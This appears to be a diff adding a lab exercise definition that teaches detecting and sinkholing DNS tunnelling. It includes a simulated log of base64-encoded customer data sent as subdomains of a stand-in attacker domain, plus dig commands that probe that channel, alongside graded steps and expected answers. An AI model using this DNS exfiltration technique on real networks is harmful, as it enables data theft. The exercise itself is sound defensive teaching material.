@@ -1,0 +1,112 @@
+id: 93-talkative-names
+title: "Talkative names"
+topic: "DNS tunnelling, DNS logs, sinkholes"
+skills: [dns, logs, packets]
+proves: "Finds data smuggled out through DNS, and stops it"
+brief: >
+  The firewall lets nobody out, except to ask DNS. Everybody needs DNS. That's why some burglars carry the loot out through it, piece by piece. The DNS machine has written down every question, in /var/log/queries.log.
+
+networks:
+  - { id: office, name: office, subnet: 10.10.0.0/24 }
+
+machines:
+  - { id: laptop, kind: laptop, user: dev, terminal: true, networks: { office: 10.10.0.10 } }
+  - id: dns
+    kind: dns
+    user: dev
+    networks: { office: 10.10.0.53 }
+    services:
+      - { name: sshd, port: 22 }
+      - { name: dnsmasq, port: 53, transport: udp }
+      - { name: dnsmasq, port: 53 }
+    files:
+      /var/log/queries.log: |
+        Mar 12 09:10:00 dnsmasq[20]: query[A] shop.lab from 10.10.0.31
+        Mar 12 09:10:01 dnsmasq[20]: query[A] Y3VzdG9tZXIgbGlz.t.evil.lab from 10.10.0.66
+        Mar 12 09:10:02 dnsmasq[20]: query[A] shop.lab from 10.10.0.10
+        Mar 12 09:10:03 dnsmasq[20]: query[A] dDogYWxleEBvZmZp.t.evil.lab from 10.10.0.66
+        Mar 12 09:10:04 dnsmasq[20]: query[A] mail.lab from 10.10.0.31
+        Mar 12 09:10:05 dnsmasq[20]: query[A] shop.lab from 10.10.0.31
+        Mar 12 09:10:06 dnsmasq[20]: query[A] Y2UubGFiLCBraW1A.t.evil.lab from 10.10.0.66
+        Mar 12 09:10:07 dnsmasq[20]: query[A] shop.lab from 10.10.0.10
+        Mar 12 09:10:08 dnsmasq[20]: query[A] b2ZmaWNlLmxhYiwg.t.evil.lab from 10.10.0.66
+        Mar 12 09:10:09 dnsmasq[20]: query[A] mail.lab from 10.10.0.31
+        Mar 12 09:10:10 dnsmasq[20]: query[A] shop.lab from 10.10.0.31
+        Mar 12 09:10:11 dnsmasq[20]: query[A] c2FtQG9mZmljZS5s.t.evil.lab from 10.10.0.66
+        Mar 12 09:10:12 dnsmasq[20]: query[A] shop.lab from 10.10.0.10
+        Mar 12 09:10:13 dnsmasq[20]: query[A] YWIh.t.evil.lab from 10.10.0.66
+        Mar 12 09:10:14 dnsmasq[20]: query[A] mail.lab from 10.10.0.31
+  - id: pc-06
+    kind: server
+    user: dev
+    networks: { office: 10.10.0.66 }
+    services:
+      - { name: sshd, port: 22 }
+
+dns_records:
+  shop.lab: 10.10.0.20
+  t.evil.lab: 10.10.0.99
+
+target_connections:
+  - from: dns
+    to: dns
+    kind: command
+    label: "Read some lines"
+    command: "tail -n 6 /var/log/queries.log"
+    match: '(tail|head|cat|less)\b.*queries\.log'
+    expect: 'evil\.lab'
+    about: "Who asked for which name. Some of the names look like a cat walked over the keyboard."
+  - from: dns
+    to: dns
+    kind: command
+    label: "Count the questions by machine"
+    command: "awk '{print $8}' /var/log/queries.log | sort | uniq -c | sort -rn"
+    match: 'queries\.log.*uniq\s+-c'
+    expect: '10\.10\.0\.66'
+    about: "10.10.0.66 asks the most. It's a normal office computer."
+  - from: dns
+    to: dns
+    kind: command
+    label: "See what it asks for"
+    command: "grep 10.10.0.66 /var/log/queries.log | awk '{print $6}'"
+    match: '10\.10\.0\.66.*queries\.log|queries\.log.*10\.10\.0\.66'
+    expect: 'Y3VzdG9tZXIgbGlz'
+    about: "Never the same name twice, and all under evil.lab. Whoever owns evil.lab sees every one of these questions arrive."
+  - from: dns
+    to: dns
+    kind: command
+    label: "Put the pieces together"
+    command: "grep evil /var/log/queries.log | awk '{print $6}' | cut -d. -f1 | base64 -d"
+    match: 'queries\.log.*base64\s+(-d|--decode)'
+    expect: 'customer list'
+    about: "The customer list! The names *are* the data, cut into pieces."
+  - from: pc-06
+    to: dns
+    kind: command
+    label: "Prove that the way is open"
+    command: "dig +short more-loot.t.evil.lab; dig +short t.evil.lab"
+    match: '^dig\b.*evil\.lab'
+    expect: '10\.10\.0\.99'
+    about: "The name exists out there, so the way is open."
+  - from: dns
+    to: dns
+    kind: command
+    label: "Dig a hole for it"
+    command: "sudo sed -i '/evil.lab/d' /etc/dnsmasq.conf; echo 'address=/evil.lab/0.0.0.0' | sudo tee -a /etc/dnsmasq.conf; sudo systemctl restart dnsmasq"
+    match: 'systemctl\s+re(start|load)\s+dnsmasq'
+    about: "Your DNS now answers everything under evil.lab by itself, with an address that leads nowhere. The questions never leave the house. This is called a *sinkhole*."
+  - from: pc-06
+    to: dns
+    kind: command
+    label: "Try to smuggle again"
+    command: "dig +short more-loot.t.evil.lab"
+    match: '^dig\b.*evil\.lab'
+    expect: '0\.0\.0\.0'
+    about: "`0.0.0.0`: the end of the road."
+  - from: dns
+    to: dns
+    kind: command
+    label: "Close the side door"
+    command: "sudo iptables -A INPUT -s 10.10.0.66 -j DROP"
+    match: 'iptables\b.*INPUT.*10\.10\.0\.66.*(DROP|REJECT)'
+    about: "And cut off the computer itself, until somebody has looked at it. Something is running there that shouldn't."
